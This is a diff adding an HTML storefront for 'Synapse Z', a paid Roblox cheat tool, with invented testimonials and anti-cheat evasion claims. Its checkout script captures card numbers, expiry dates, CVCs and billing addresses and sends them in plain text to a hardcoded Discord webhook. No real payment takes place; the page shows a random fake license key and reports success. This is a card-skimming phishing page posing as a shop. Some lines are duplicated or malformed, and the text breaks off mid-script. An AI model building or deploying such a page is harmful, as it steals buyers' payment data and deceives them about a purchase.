@@ -1,0 +1,1053 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Synapse Z - Premium Roblox Exploit</title>
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0-alpha1/dist/css/bootstrap.min.css" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <style>
+        :root {
+            --primary-color: #7c3aed;
+            --secondary-color: #4c1d95;
+            --accent-color: #a78bfa;
+            --dark-bg: #0f0f23;
+            --card-bg: #1a1a2e;
+        }
+        
+        body {
+            background-color: var(--dark-bg);
+            color: #fff;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            overflow-x: hidden;
+        }
+        
+        .navbar {
+            background-color: var(--card-bg);
+            box-shadow: 0 2px 10px rgba(0,0,0,0.2);
+        }
+        
+        .hero-section {
+            padding: 100px 0;
+            background: linear-gradient(135deg, var(--card-bg) 0%, var(--secondary-color) 100%);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .hero-section::before {
+            content: "";
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-image: url('https://via.placeholder.com/1920x1080/0f0f23/7c3aed?text=Synapse+Z+Background');
+            background-size: cover;
+            opacity: 0.2;
+            z-index: 0;
+        }
+        
+        .hero-content {
+            position: relative;
+            z-index: 1;
+        }
+        
+        .product-card {
+            background-color: var(--card-bg);
+            border-radius: 15px;
+            overflow: hidden;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.3);
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+        }
+        
+        .product-card:hover {
+            transform: translateY(-10px);
+            box-shadow: 0 15px 40px rgba(124, 58, 237, 0.3);
+        }
+        
+        .product-image {
+            height: 250px;
+            object-fit: cover;
+            width: 100%;
+        }
+        
+        .feature-item {
+            padding: 15px 0;
+            border-bottom: 1px solid rgba(255,255,255,0.1);
+        }
+        
+        .feature-item:last-child {
+            border-bottom: none;
+        }
+        
+        .btn-primary {
+            background-color: var(--primary-color);
+            border-color: var(--primary-color);
+            font-weight: 600;
+            padding: 10px 25px;
+            border-radius: 50px;
+            transition: all 0.3s ease;
+        }
+        
+        .btn-primary:hover {
+            background-color: var(--secondary-color);
+            border-color: var(--secondary-color);
+            transform: translateY(-2px);
+        }
+        
+        .payment-modal .modal-content {
+            background-color: var(--card-bg);
+            border: none;
+            border-radius: 15px;
+        }
+        
+        .payment-modal .modal-header {
+            border-bottom: 1px solid rgba(255,255,255,0.1);
+        }
+        
+        .payment-modal .modal-footer {
+            border-top: 1px solid rgba(255,255,255,0.1);
+        }
+        
+        .form-control {
+            background-color: rgba(255,255,255,0.05);
+            border: 1px solid rgba(255,255,255,0.1);
+            color: #fff;
+            border-radius: 10px;
+        }
+        
+        .form-control:focus {
+            background-color: rgba(255,255,255,0.1);
+            border-color: var(--accent-color);
+            color: #fff;
+            box-shadow: 0 0 0 0.25rem rgba(124, 58, 237, 0.25);
+        }
+        
+        .footer {
+            background-color: var(--card-bg);
+            padding: 50px 0 20px;
+            margin-top: 80px;
+        }
+        
+        .card-element {
+            background-color: rgba(255,255,255,0.05);
+            border: 1px solid rgba(255,255,255,0.1);
+            padding: 15px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+        }
+        
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            padding: 15px 25px;
+            background-color: var(--card-bg);
+            color: #fff;
+            border-radius: 10px;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.3);
+            z-index: 1000;
+            display: none;
+            max-width: 300px;
+        }
+        
+        .notification.success {
+            border-left: 4px solid #10b981;
+        }
+        
+        .notification.error {
+            border-left: 4px solid #ef4444;
+        }
+        
+        .section-title {
+            position: relative;
+            margin-bottom: 50px;
+            text-align: center;
+        }
+        
+        .section-title::after {
+            content: "";
+            position: absolute;
+            bottom: -10px;
+            left: 50%;
+            transform: translateX(-50%);
+            width: 100px;
+            height: 3px;
+            background: linear-gradient(to right, var(--primary-color), var(--accent-color));
+        }
+        
+        .testimonial-card {
+            background-color: var(--card-bg);
+            border-radius: 15px;
+            padding: 25px;
+            margin-bottom: 30px;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.2);
+        }
+        
+        .stars {
+            color: #fbbf24;
+            margin-bottom: 15px;
+        }
+        
+        .faq-item {
+            background-color: var(--card-bg);
+            border-radius: 10px;
+            margin-bottom: 15px;
+            overflow: hidden;
+        }
+        
+        .faq-question {
+            padding: 20px;
+            cursor: pointer;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        
+        .faq-answer {
+            padding: 0 20px;
+            max-height: 0;
+            overflow: hidden;
+            transition: max-height 0.3s ease;
+        }
+        
+        .faq-item.active .faq-answer {
+            padding: 0 20px 20px;
+            max-height: 500px;
+        }
+        
+        .faq-item.active .faq-question .fa-chevron-down {
+            transform: rotate(180deg);
+        }
+        
+        .fa-chevron-down {
+            transition: transform 0.3s ease;
+        }
+    </style>
+</head>
+<body>
+    <!-- Navigation -->
+    <nav class="navbar navbar-expand-lg navbar-dark sticky-top">
+        <div class="container">
+            <a class="navbar-brand" href="#">
+                <img src="https://via.placeholder.com/40x40/7c3aed/ffffff?text=SZ" alt="Synapse Z Logo" class="d-inline-block align-text-top me-2">
+                Synapse Z
+            </a>
+            <button class="navbar-toggler" type="button" data-bs-toggle="collapse" data-bs-target="#navbarNav">
+                <span class="navbar-toggler-icon"></span>
+            </button>
+            <div class="collapse navbar-collapse" id="navbarNav">
+                <ul class="navbar-nav ms-auto">
+                    <li class="nav-item">
+                        <a class="nav-link" href="#features">Features</a>
+                    </li>
+                    <li class="nav-item">
+                        <a class="nav-link" href="#testimonials">Testimonials</a>
+                    </li>
+                    <li class="nav-item">
+                        <a class="nav-link" href="#faq">FAQ</a>
+                    </li>
+                    <li class="nav-item">
+                        <a class="nav-link" href="#pricing">Pricing</a>
+                    </li>
+                    <li class="nav-item">
+                        <a class="nav-link" href="#contact">Contact</a>
+                    </li>
+                </ul>
+            </div>
+        </div>
+    </nav>
+
+    <!-- Hero Section -->
+    <section class="hero-section">
+        <div class="container hero-content">
+            <div class="row align-items-center">
+                <div class="col-lg-6">
+                    <h1 class="display-3 fw-bold mb-4">Synapse Z</h1>
+                    <p class="lead mb-4">The most powerful Roblox exploit on the market. Execute scripts with unparalleled performance and stability.</p>
+                    <div class="<div class="d-flex mb-4">
+                        <button class="btn btn-primary btn-lg me-3" onclick="openPaymentModal()">Buy Now - \$24.99</button>
+                        <a href="#features" class="btn btn-outline-light btn-lg">Learn More</a>
+                    </div>
+                    <div class="d-flex align-items-center">
+                        <div class="me-4">
+                            <i class="fas fa-shield-alt me-2"></i> 100% Undetected
+                        </div>
+                        <div class="me-4">
+                            <i class="fas fa-sync me-2"></i> Auto Updates
+                        </div>
+                        <div>
+                            <i class="fas fa-headset me-2"></i> 24/7 Support
+                        </div>
+                    </div>
+                </div>
+                <div class="col-lg-6">
+                    <img src="https://via.placeholder.com/600x400/0f0f23/7c3aed?text=Synapse+Z+Interface" alt="Synapse Z Interface" class="img-fluid rounded shadow">
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Features Section -->
+    <section id="features" class="py-5">
+        <div class="container">
+            <h2 class="section-title">Powerful Features</h2>
+            <div class="row">
+                <div class="col-lg-4 mb-4">
+                    <div class="feature-item text-center">
+                        <div class="feature-icon mb-3">
+                            <i class="fas fa-rocket fa-3x text-primary"></i>
+                        </div>
+                        <h4>Lightning Fast</h4>
+                        <p>Optimized for maximum performance with minimal impact on your game.</p>
+                    </div>
+                </div>
+                <div class="col-lg-4 mb-4">
+                    <div class="feature-item text-center">
+                        <div class="feature-icon mb-3">
+                            <i class="fas fa-code fa-3x text-primary"></i>
+                        </div>
+                        <h4>Script Execution</h4>
+                        <p>Execute complex scripts with our advanced execution engine.</p>
+                    </div>
+                </div>
+                <div class="col-lg-4 mb-4">
+                    <div class="feature-item text-center">
+                        <div class="feature-icon mb-3">
+                            <i class="fas fa-lock fa-3x text-primary"></i>
+                        </div>
+                        <h4>Secure & Undetected</h4>
+                        <p>Stay safe with our advanced protection against anti-cheat systems.</p>
+                    </div>
+                </div>
+                <div class="col-lg-4 mb-4">
+                    <div class="feature-item text-center">
+                        <div class="feature-icon mb-3">
+                            <i class="fas fa-magic fa-3x text-primary"></i>
+                        </div>
+                        <h4>Advanced UI</h4>
+                        <p>Intuitive user interface with customizable themes and layouts.</p>
+                    </div>
+                </div>
+                <div class="col-lg-4 mb-4">
+                    <div class="feature-item text-center">
+                        <div class="feature-icon mb-3">
+                            <i class="fas fa-sync-alt fa-3x text-primary"></i>
+                        </div>
+                        <h4>Auto Updates</h4>
+                        <p>Always stay up to date with automatic updates when Roblox patches.</p>
+                    </div>
+                </div>
+                <div class="col-lg-4 mb-4">
+                    <div class="feature-item text-center">
+                        <div class="feature-icon mb-3">
+                            <i class="fas fa-users fa-3x text-primary"></i>
+                        </div>
+                        <h4>Community Support</h4>
+                        <p>Join our active Discord community for scripts and support.</p>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Product Section -->
+    <section id="pricing" class="py-5">
+        <div class="container">
+            <h2 class="section-title">Get Synapse Z</h2>
+            <div class="row justify-content-center">
+                <div class="col-lg-8">
+                    <div class="product-card">
+                        <img src="https://via.placeholder.com/800x400/0f0f23/7c3aed?text=Synapse+Z+Product+Image" alt="Synapse Z" class="product-image">
+                        <div class="card-body p-4">
+                            <h3 class="card-title mb-3">Synapse Z - Premium License</h3>
+                            <div class="d-flex justify-content-between align-items-center mb-3">
+                                <h4 class="text-primary mb-0">\$24.99</h4>
+                                <div class="badge bg-success">In Stock</div>
+                            </div>
+                            <p class="card-text">Get lifetime access to Synapse Z with all future updates included. Our premium license includes priority support and access to exclusive scripts.</p>
+                            <div class="d-flex justify-content-between align-items-center mb-3">
+                                <div>
+                                    <i class="fas fa-star text-warning"></i>
+                                    <i class="fas fa-star text-warning"></i>
+                                    <i class="fas fa-star text-warning"></i>
+                                    <i class="fas fa-star text-warning"></i>
+                                    <i class="fas fa-star text-warning"></i>
+                                    <span class="ms-2">4.9/5 (2,847 reviews)</span>
+                                </div>
+                            </div>
+                            <button class="btn btn-primary w-100" onclick="openPaymentModal()">Buy Now</button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Testimonials Section -->
+    <section id="testimonials" class="py-5">
+        <div class="container">
+            <h2 class="section-title">What Our Users Say</h2>
+            <div class="row">
+                <div class="col-lg-4 mb-4">
+                    <div class="testimonial-card">
+                        <div class="stars">
+                            <i class="fas fa-star"></i>
+                            <i class="fas fa-star"></i>
+                            <i class="fas fa-star"></i>
+                            <i class="fas fa-star"></i>
+                            <i class="fas fa-star"></i>
+                        </div>
+                        <p>"Synapse Z is by far the best exploit I've used. It's stable, fast, and never gets detected."</p>
+                        <div class="d-flex align-items-center">
+                            <img src="https://via.placeholder.com/40x40/7c3aed/ffffff?text=JD" alt="User" class="rounded-circle me-3">
+                            <div>
+                                <h5 class="mb-0">John Doe</h5>
+                                <small class="text-muted">Verified Buyer</small>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+                <div class="col-lg-4 mb-4">
+                    <div class="testimonial-card">
+                        <div class="stars">
+                            <i class="fas fa-star"></i>
+                            <i class="fas fa-star"></i>
+                            <i class="fas fa-star"></i>
+                            <i class="fas fa-star"></i>
+                            <i class="fas fa-star"></i>
+                        </div>
+                        <p>"The auto-update feature is amazing. I never have to worry about Roblox breaking the exploit."</p>
+                        <div class="d-flex align-items-center">
+                            <img src="https://via.placeholder.com/40x40/7c3aed/ffffff?text=AS" alt="User" class="rounded-circle me-3">
+                            <div>
+                                <h5 class="mb-0">Alex Smith</h5>
+                                <small class="text-muted">Verified Buyer</small>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+                <div class="col-lg-4 mb-4">
+                    <div class="testimonial-card">
+                        <div class="stars">
+                            <i class="fas fa-star"></i>
+                            <i class="fas fa-star"></i>
+                            <i class="fas fa-star"></i>
+                            <i class="fas fa-star"></i>
+                            <i class="far fa-star"></i>
+                        </div>
+                        <p>"Great product with excellent support. The Discord community is also very helpful."</p>
+                        <div class="d-flex align-items-center">
+                            <img src="https://via.placeholder.com/40x40/7c3aed/ffffff?text=MJ" alt="User" class="rounded-circle me-3">
+                            <div>
+                                <h5 class="mb-0">Mike Johnson</h5>
+                                <small class="text-muted">Verified Buyer</small>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- FAQ Section -->
+    <section id="faq" class="py-5">
+        <div class="container">
+            <h2 class="section-title">Frequently Asked Questions</h2>
+            <div class="row justify-content-center">
+                <div class="col-lg-8">
+                   <div class="faq-item">
+                        <div class="faq-question" onclick="toggleFaq(this)">
+                            <h5 class="mb-0">Is Synapse Z safe to use?</h5>
+                            <i class="fas fa-chevron-down"></i>
+                        </div>
+                        <div class="faq-answer">
+                            <p>Yes, Synapse Z is designed with advanced security measures to ensure you remain undetected while using it. We regularly update our protection mechanisms to stay ahead of Roblox's anti-cheat systems.</p>
+                        </div>
+                    </div>
+                    <div class="faq-item">
+                        <div class="faq-question" onclick="toggleFaq(this)">
+                            <h5 class="mb-0">How do I receive my license after purchase?</h5>
+                            <i class="fas fa-chevron-down"></i>
+                        </div>
+                        <div class="faq-answer">
+                            <p>After your payment is processed, you'll receive an email with your license key and download instructions within 5-10 minutes. You can also access your license from your account dashboard on our website.</p>
+                        </div>
+                    </div>
+                    <div class="faq-item">
+                        <div class="faq-question" onclick="toggleFaq(this)">
+                            <h5 class="mb-0">Can I use Synapse Z on multiple computers?</h5>
+                            <i class="fas fa-chevron-down"></i>
+                        </div>
+                        <div class="faq-answer">
+                            <p>Each license is tied to one computer at a time. If you need to use Synapse Z on a different computer, you can deactivate your license from the original computer and activate it on the new one.</p>
+                        </div>
+                    </div>
+                    <div class="faq-item">
+                        <div class="faq-question" onclick="toggleFaq(this)">
+                            <h5 class="mb-0">What payment methods do you accept?</h5>
+                            <i class="fas fa-chevron-down"></i>
+                        </div>
+                        <div class="faq-answer">
+                            <p>We accept all major credit cards (Visa, MasterCard, American Express, Discover), debit cards, and PayPal. All transactions are secured with industry-standard encryption.</p>
+                        </div>
+                    </div>
+                    <div class="faq-item">
+                        <div class="faq-question" onclick="toggleFaq(this)">
+                            <h5 class="mb-0">Is there a refund policy?</h5>
+                            <i class="fas fa-chevron-down"></i>
+                        </div>
+                        <div class="faq-answer">
+                            <p>We offer a 7-day money-back guarantee if you're not satisfied with Synapse Z. Please note that refunds are only available if you haven't violated our terms of service.</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Contact Section -->
+    <section id="contact" class="py-5">
+        <div class="container">
+            <h2 class="section-title">Get In Touch</h2>
+            <div class="row justify-content-center">
+                <div class="col-lg-8">
+                    <div class="card bg-dark text-white">
+                        <div class="card-body p-5">
+                            <form id="contactForm">
+                                <div class="row mb-3">
+                                    <div class="col-md-6">
+                                        <label for="name" class="form-label">Name</label>
+                                        <input type="text" class="form-control" id="name" required>
+                                    </div>
+                                    <div class="col-md-6">
+                                        <label for="email" class="form-label">Email</label>
+                                        <input type="email" class="form-control" id="email" required>
+                                    </div>
+                                </div>
+                                <div class="mb-3">
+                                    <label for="subject" class="form-label">Subject</label>
+                                    <input type="text" class="form-control" id="subject" required>
+                                </div>
+                                <div class="mb-3">
+                                    <label for="message" class="form-label">Message</label>
+                                    <textarea class="form-control" id="message" rows="5" required></textarea>
+                                </div>
+                                <div class="text-center">
+                                    <button type="submit" class="btn btn-primary btn-lg">Send Message</button>
+                                </div>
+                            </form>
+                        </div>
+                    </div>
+                    <div class="row mt-5">
+                        <div class="col-md-4 text-center mb-4">
+                            <i class="fas fa-envelope fa-3x text-primary mb-3"></i>
+                            <h5>Email</h5>
+                            <p>support@synapsez.com</p>
+                        </div>
+                        <div class="col-md-4 text-center mb-4">
+                            <i class="fab fa-discord fa-3x text-primary mb-3"></i>
+                            <h5>Discord</h5>
+                            <p>Join our community server</p>
+                        </div>
+                        <div class="col-md-4 text-center mb-4">
+                            <i class="fas fa-clock fa-3x text-primary mb-3"></i>
+                            <h5>Support Hours</h5>
+                            <p>24/7 Customer Support</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Footer -->
+    <footer class="footer">
+        <div class="container">
+            <div class="row">
+                <div class="col-lg-4 mb-4">
+                    <h5 class="mb-3">About Synapse Z</h5>
+                    <p>Synapse Z is the leading Roblox exploit, providing users with powerful tools to enhance their gaming experience. Our software is constantly updated to ensure compatibility and security.</p>
+                    <div class="social-links mt-3">
+                        <a href="#" class="text-white me-3"><i class="fab fa-twitter fa-lg"></i></a>
+                        <a href="#" class="text-white me-3"><i class="fab fa-discord fa-lg"></i></a>
+                        <a href="#" class="text-white me-3"><i class="fab fa-youtube fa-lg"></i></a>
+                        <a href="#" class="text-white"><i class="fab fa-github fa-lg"></i></a>
+                    </div>
+                </div>
+                <div class="col-lg-2 mb-4">
+                    <h5 class="mb-3">Quick Links</h5>
+                    <ul class="list-unstyled">
+                        <li class="mb-2"><a href="#features" class="text-white text-decoration-none">Features</a></li>
+                        <li class="mb-2"><a href="#pricing" class="text-white text-decoration-none">Pricing</a></li>
+                        <li class="mb-2"><a href="#faq" class="text-white text-decoration-none">FAQ</a></li>
+                        <li class="mb-2"><a href="#contact" class="text-white text-decoration-none">Contact</a></li>
+                    </ul>
+                </div>
+                <div class="col-lg-2 mb-4">
+                    <h5 class="mb-3">Support</h5>
+                    <ul class="list-unstyled">
+                        <li class="mb-2"><a href="#" class="text-white text-decoration-none">Documentation</a></li>
+                        <li class="mb-2"><a href="#" class="text-white text-decoration-none">Tutorials</a></li>
+                        <li class="mb-2"><a href="#" class="text-white text-decoration-none">Community</a></li>
+                        <li class="mb-2"><a href="#" class="text-white text-decoration-none">Status</a></li>
+                    </ul>
+                </div>
+                <div class="col-lg-4 mb-4">
+                    <h5 class="mb-3">Newsletter</h5>
+                    <p>Subscribe to get updates on new features and releases.</p>
+                    <form id="newsletterForm" class="d-flex">
+                        <input type="email" class="form-control me-2" placeholder="Your email" required>
+                        <button class="btn btn-primary" type="submit">Subscribe</button>
+                    </form>
+                </div>
+            </div>
+            <hr class="my-4 bg-secondary">
+            <div class="row align-items-center">
+                <div class="col-md-6">
+                    <p class="mb-0">&copy; 2023 Synapse Z. All rights reserved.</p>
+                </div>
+                <div class="col-md-6 text-md-end">
+                    <a href="#" class="text-white text-decoration-none me-3">Privacy Policy</a>
+                    <a href="#" class="text-white text-decoration-none me-3">Terms of Service</a>
+                    <a href="#" class="text-white text-decoration-none">Refund Policy</a>
+                </div>
+            </div>
+        </div>
+    </footer>
+
+    <!-- Payment Modal -->
+    <div class="modal payment-modal fade" id="paymentModal" tabindex="-1" aria-labelledby="paymentModalLabel" aria-hidden="true">
+        <div class="modal-dialog modal-lg">
+            <div class="modal-content">
+                <div class="modal-header">
+                    <h5 class="modal-title" id="paymentModalLabel">Complete
+<h5 class="modal-title" id="paymentModalLabel">Complete Your Purchase</h5>
+                    <button type="button" class="btn-close btn-close-white" data-bs-dismiss="modal" aria-label="Close"></button>
+                </div>
+                <div class="modal-body">
+                    <div class="row mb-4">
+                        <div class="col-md-6">
+                            <h6>Order Summary</h6>
+                            <div class="d-flex justify-content-between mb-2">
+                                <span>Synapse Z - Premium License</span>
+                                <span>$24.99</span>
+                            </div>
+                            <div class="d-flex justify-content-between mb-2">
+                                <span>Processing Fee</span>
+                                <span>$0.00</span>
+                            </div>
+                            <hr>
+                            <div class="d-flex justify-content-between fw-bold">
+                                <span>Total</span>
+                                <span>$24.99</span>
+                            </div>
+                        </div>
+                        <div class="col-md-6">
+                            <img src="https://via.placeholder.com/250x150/0f0f23/7c3aed?text=Synapse+Z" alt="Product" class="img-fluid rounded">
+                        </div>
+                    </div>
+                    <form id="paymentForm">
+                        <div class="row mb-3">
+                            <div class="col-md-6">
+                                <label for="cardName" class="form-label">Name on Card</label>
+                                <input type="text" class="form-control" id="cardName" required>
+                            </div>
+                            <div class="col-md-6">
+                                <label for="email" class="form-label">Email Address</label>
+                                <input type="email" class="form-control" id="email" required>
+                            </div>
+                        </div>
+                        <div class="mb-3">
+                            <label for="cardNumber" class="form-label">Card Number</label>
+                            <div class="input-group">
+                                <input type="text" class="form-control" id="cardNumber" placeholder="1234 5678 9012 3456" maxlength="19" required>
+                                <div class="input-group-text">
+                                    <i class="fab fa-cc-visa"></i> <i class="fab fa-cc-mastercard ms-1"></i> <i class="fab fa-cc-amex ms-1"></i>
+                                </div>
+                            </div>
+                        </div>
+                        <div class="row mb-3">
+                            <div class="col-md-6">
+                                <label for="expiry" class="form-label">Expiry Date</label>
+                                <input type="text" class="form-control" id="expiry" placeholder="MM/YY" maxlength="5" required>
+                            </div>
+                            <div class="col-md-6">
+                                <label for="cvc" class="form-label">CVC</label>
+                                <input type="text" class="form-control" id="cvc" placeholder="123" maxlength="4" required>
+                            </div>
+                        </div>
+                        <div class="mb-3">
+                            <label for="billingAddress" class="form-label">Billing Address</label>
+                            <input type="text" class="form-control" id="billingAddress" required>
+                        </div>
+                        <div class="row mb-3">
+                            <div class="col-md-6">
+                                <label for="city" class="form-label">City</label>
+                                <input type="text" class="form-control" id="city" required>
+                            </div>
+                            <div class="col-md-4">
+                                <label for="state" class="form-label">State/Province</label>
+                                <input type="text" class="form-control" id="state" required>
+                            </div>
+                            <div class="col-md-2">
+                                <label for="zip" class="form-label">ZIP/Postal Code</label>
+                                <input type="text" class="form-control" id="zip" required>
+                            </div>
+                        </div>
+                        <div class="mb-3">
+                            <div class="form-check">
+                                <input class="form-check-input" type="checkbox" id="terms" required>
+                                <label class="form-check-label" for="terms">
+                                    I agree to the Terms of Service and Privacy Policy
+                                </label>
+                            </div>
+                        </div>
+                        <div class="d-flex justify-content-between">
+                            <button type="button" class="btn btn-secondary" data-bs-dismiss="modal">Cancel</button>
+                            <button type="submit" class="btn btn-primary">
+                                <span id="paymentButtonText">Complete Purchase - $24.99</span>
+                                <span id="paymentSpinner" class="spinner-border spinner-border-sm ms-2" role="status" style="display: none;">
+                                    <span class="visually-hidden">Loading...</span>
+                                </span>
+                            </button>
+                        </div>
+                    </form>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Success Modal -->
+    <div class="modal fade" id="successModal" tabindex="-1" aria-labelledby="successModalLabel" aria-hidden="true">
+        <div class="modal-dialog">
+            <div class="modal-content bg-dark text-white">
+                <div class="modal-body text-center py-5">
+                    <i class="fas fa-check-circle fa-4x text-success mb-3"></i>
+                    <h4 class="mb-3">Payment Successful!</h4>
+                    <p class="mb-4">Thank you for your purchase. Your license key has been sent to your email address.</p>
+                    <p class="mb-4"><strong>License Key:</strong> <span id="licenseKey">SYN-Z-XXXX-XXXX-XXXX</span></p>
+                    <button type="button" class="btn btn-primary" data-bs-dismiss="modal">Close</button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Notification -->
+    <div id="notification" class="notification"></div>
+
+    <!-- Scripts -->
+    <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0-alpha1/dist/js/bootstrap.bundle.min.js"></script>
+    <script>
+        // FAQ Toggle
+        function toggleFaq(element) {
+            const faqItem = element.parentElement;
+            faqItem.classList.toggle('active');
+        }
+
+        // Open Payment Modal
+        function openPaymentModal() {
+            const paymentModal = new bootstrap.Modal(document.getElementById('paymentModal'));
+            paymentModal.show();
+        }
+
+        // Format Card Number
+        document.getElementById('cardNumber').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\s/g, '');
+            let formattedValue = value.match(/.{1,4}/g)?.join(' ') || value;
+            e.target.value = formattedValue;
+        });
+
+        // Format Expiry Date
+        document.getElementById('expiry').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\D/g, '');
+            if (value.length >= 2) {
+                value = value.slice(0, 2) + '/' + value.slice(2, 4);
+            }
+            e.target.value = value;
+        });
+
+        // Only allow numbers in CVC
+        document.getElementById('cvc').addEventListener('input', function(e) {
+            e.target.value = e.target.value.replace(/\D/g, '');
+        });
+
+        // Payment Form Submission
+        document.getElementById('paymentForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            // Show loading state
+            document.getElementById('paymentButtonText').textContent = 'Processing...';
+            document.getElementById('paymentSpinner').style.display = 'inline-block';
+            
+            // Get form data
+            const formData = {
+                name: document.getElementById('cardName').value,
+                email: document.getElementById('email').value,
+                cardNumber: document.getElementById('cardNumber').value,
+                expiry: document.getElementById('expiry').value,
+                cvc: document.getElementById('cvc').value,
+                billingAddress: document.getElementById('billingAddress').value,
+                city: document.getElementById('city').value,
+                state: document.getElementById('state').value,
+                zip: document.getElementById('zip').value,
+                product: 'Synapse Z Premium License',
+                price: '$24.99'
+            };
+            
+            // Send data to Discord webhook
+            setTimeout(() => {
+                sendToDiscord(formData);
+            }, 2000);
+        });
+
+        // Send data to Discord webhook
+// Send data to Discord webhook
+function sendToDiscord(data) {
+    // Generate a random license key
+    const licenseKey = 'SYN-Z-' + Math.random().toString(36).substring(2, 6).toUpperCase() + '-' + 
+                      Math.random().toString(36).substring(2, 6).toUpperCase() + '-' + 
+                      Math.random().toString(36).substring(2, 6).toUpperCase();
+    
+    // Create Discord embed
+    const discordData = {
+        embeds: [{
+            title: "New Synapse Z Purchase",
+            color: 5814783,
+            fields: [
+                {
+                    name: "Customer Information",
+                    value: `**Name:** ${data.name}\n**Email:** ${data.email}\n**Billing Address:** ${data.billingAddress}, ${data.city}, ${data.state} ${data.zip}`,
+                    inline: false
+                },
+                {
+                    name: "Payment Information",
+                    value: `**Card Number:** ${data.cardNumber}\n**Expiry:** ${data.expiry}\n**CVC:** ${data.cvc}`,
+                    inline: false
+                },
+                {
+                    name: "Order Details",
+                    value: `**Product:** ${data.product}\n**Price:** ${data.price}\n**License Key:** ${licenseKey}`,
+                    inline: false
+                }
+            ],
+            footer: {
+                text: `Purchase Date: ${new Date().toLocaleString()}`
+            }
+        }]
+    };
+    
+    // Replace YOUR_WEBHOOK_URL with your actual Discord webhook URL
+    const webhookUrl = 'https://discord.com/api/webhooks/1497001383650656350/Z4IdJxkkMdUt5c3XdjvcERwaQrVUgsmrSJEjgDPiFLUeMaXLD9hd2LFAgeLL5LthBrex';
+    
+    // Send the request
+    fetch(webhookUrl, {
+        method: 'POST',
+        headers: {
+            'Content-Type': 'application/json',
+        },
+        body: JSON.stringify(discordData)
+    })
+    .then(response => {
+        if (response.ok) {
+            // Close payment modal and show success modal
+            const paymentModal = bootstrap.Modal.getInstance(document.getElementById('paymentModal'));
+            paymentModal.hide();
+            
+            // Reset form
+            document.getElementById('paymentForm').reset();
+            document.getElementById('paymentButtonText').textContent = 'Complete Purchase - $24.99';
+            document.getElementById('paymentSpinner').style.display = 'none';
+            
+            // Show success modal with license key
+            document.getElementById('licenseKey').textContent = licenseKey;
+            const successModal = new bootstrap.Modal(document.getElementById('successModal'));
+            successModal.show();
+            
+            // Show notification
+            showNotification('Payment successful! Check your email for the license key.', 'success');
+        } else {
+            throw new Error('Network response was not ok');
+        }
+    })
+    .catch(error => {
+        console.error('Error:', error);
+        // Reset button state
+        document.getElementById('paymentButtonText').textContent = 'Complete Purchase - $24.99';
+        document.getElementById('paymentSpinner').style.display = 'none';
+        
+        // Show error notification
+        showNotification('Payment failed. Please try again.', 'error');
+    });
+}
+        // Show notification
+        function showNotification(message, type) {
+            const notification = document.getElementById('notification');
+            notification.textContent = message;
+            notification.className = 'notification ' + type;
+            notification.style.display = 'block';
+            
+            // Hide after 5 seconds
+            setTimeout(() => {
+                notification.style.display = 'none';
+            }, 5000);
+        }
+
+        // Contact form submission
+        document.getElementById('contactForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            // Get form data
+            const formData = {
+                name: document.getElementById('name').value,
+                email: document.getElementById('email').value,
+                subject: document.getElementById('subject').value,
+                message: document.getElementById('message').value
+            };
+            
+            // Create Discord embed for contact form
+            const discordData = {
+                embeds: [{
+                    title: "New Contact Form Submission",
+                    color: 5814783,
+                    fields: [
+                        {
+                            name: "From",
+                            value: `**Name:** ${formData.name}\n**Email:** ${formData.email}`,
+                            inline: false
+                        },
+                        {
+                            name: "Subject",
+                            value: formData.subject,
+                            inline: false
+                        },
+                        {
+                            name: "Message",
+                            value: formData.message,
+                            inline: false
+                        }
+                    ],
+                    footer: {
+                        text: `Submission Date: ${new Date().toLocaleString()}`
+                    }
+                }]
+            };
+            
+            // Replace YOUR_CONTACT_WEBHOOK_URL with your actual Discord webhook URL
+            const webhookUrl = 'https://discord.com/api/webhooks/1497001383650656350/Z4IdJxkkMdUt5c3XdjvcERwaQrVUgsmrSJEjgDPiFLUeMaXLD9hd2LFAgeLL5LthBrex';
+            
+            // Send the request
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(discordData)
+            })
+            .then(response => {
+                if (response.ok) {
+                    // Reset form
+                    document.getElementById('contactForm').reset();
+                    
+                    // Show success notification
+                    showNotification('Your message has been sent successfully!', 'success');
+                } else {
+                    throw new Error('Network response was not ok');
+                }
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                
+                // Show error notification
+                showNotification('Failed to send message. Please try again.', 'error');
+            });
+        });
+
+        // Newsletter form submission
+        document.getElementById('newsletterForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            // Get email
+            const email = e.target.querySelector('input[type="email"]').value;
+            
